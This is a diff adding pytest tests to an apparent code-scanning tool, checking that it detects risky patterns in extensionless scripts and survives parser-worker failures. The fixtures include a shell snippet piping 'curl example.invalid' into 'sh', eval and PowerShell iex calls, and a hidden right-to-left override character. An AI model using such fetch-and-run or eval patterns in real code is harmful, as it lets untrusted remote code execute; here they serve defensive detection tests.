@@ -4,6 +4,8 @@ from time import monotonic
 import pytest
 
 from sentry_inspector.syntax import MAX_SOURCE, SyntaxWorker
+from sentry_inspector import scan
+from sentry_inspector.cli import main
 
 
 @pytest.fixture
@@ -39,3 +41,39 @@ def test_bounds_before_start(worker):
 def test_bad_worker_reply_is_discarded(worker, monkeypatch, reply):
     monkeypatch.setattr(worker, "_request", lambda data: reply)
     assert worker.parse("Python", "pass", {"RUN002"}) == ([], "parser_failure")
+
+
+def test_extensionless_scripts_and_cli_ranges(tmp_path, capsys):
+    examples = {
+        "install": "#!/bin/sh\ndemo() {\n  curl example.invalid |\n    sh\n}",
+        "build": "#!/usr/bin/env -S python3.14 -I\ndef demo(x):\n    eval(x)\n",
+        "tool": "#!/usr/bin/env node\nconst f = (x) => eval(x);",
+        "helper": "#!/usr/bin/env pwsh\nfunction Demo { iex $v }",
+        "unknown": "#!/bin/not-python\neval(user)",
+    }
+    for name, body in examples.items():
+        (tmp_path / name).write_text(body)
+    report = scan(tmp_path)
+    assert report["status"] == "complete"
+    assert report["inventory"]["languages"] == {
+        "Bash": 1, "PowerShell": 1, "Python": 1, "JavaScript": 1}
+    assert {f["path"] for f in report["findings"]} == set(examples) - {"unknown"}
+    assert main(["scan", str(tmp_path)]) == 0
+    assert '"install":3-4' in capsys.readouterr().out
+
+
+def test_failed_worker_preserves_text_checks_and_stops_restarting(tmp_path, monkeypatch):
+    attempts = []
+
+    def failed(self, data):
+        attempts.append(1)
+        raise BrokenPipeError("private text")
+
+    monkeypatch.setattr(SyntaxWorker, "_request", failed)
+    for i in range(5):
+        (tmp_path / f"file{i}.py").write_text("# \u202e", encoding="utf-8")
+    result = scan(tmp_path)
+    assert result["status"] == "partial" and len(attempts) == 3
+    assert len(result["findings"]) == 5
+    assert {s["reason"] for s in result["skipped"]} == {"parser_failure", "parser_unavailable"}
+    assert "private text" not in str(result)
